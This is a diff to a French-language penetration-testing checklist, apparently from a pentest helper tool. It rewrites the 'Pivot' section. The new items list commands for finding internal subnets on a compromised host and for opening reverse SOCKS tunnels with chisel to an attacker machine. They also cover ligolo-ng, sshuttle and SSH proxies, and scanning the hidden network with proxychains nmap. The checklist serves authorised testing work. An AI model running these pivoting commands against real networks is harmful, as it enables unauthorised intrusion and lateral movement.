@@ -275,8 +275,11 @@ Variables : export DC=10.10.10.10 DOMAIN=corp.local. Mots de passe et noms à ad
 
 ### Pivot
 
-- [ ] Tunnel monté :: ./chisel server -p 8000 --reverse (attaquant) puis ./chisel client ATTACKER_IP:8000 R:socks (pivot) ; ou ligolo-ng ; ou sshuttle -r user@$IP 10.10.20.0/24
-- [ ] Nouvelle machine, sections 2 à 6 reprises :: découverte fping -asgq 10.10.20.0/24 puis naabu -list alive.txt -top-ports 1000 -silent
+- [ ] Réseaux internes repérés depuis la cible :: ip a ; arp -a ; cat /etc/hosts ; route print (Windows) — note chaque sous-réseau non routable
+- [ ] Tunnel SOCKS monté (chisel) :: onglet Pivot « Chisel (serveur) », puis sur la cible : chisel client ATTACKER:8080 R:1080:socks ; proxychains vers 127.0.0.1:1080 {auto: chisel-server}
+- [ ] Ou tunnel TUN (ligolo-ng) :: onglet Pivot « Ligolo-ng (proxy) », agent sur la cible, ip route add du sous-réseau via ligolo, puis start — nmap sans proxychains {auto: ligolo-proxy}
+- [ ] Ou VPN/SSH si tu as un accès shell SSH :: onglet Pivot « sshuttle » ou « SSH proxy SOCKS (-D) » {auto: sshuttle,ssh-socks}
+- [ ] Nouvelle machine, sections 2 à 6 reprises à travers le tunnel :: proxychains nmap -sT -Pn --top-ports 1000 10.10.20.0/24 (ou directement via ligolo)
 
 ### Preuves
 
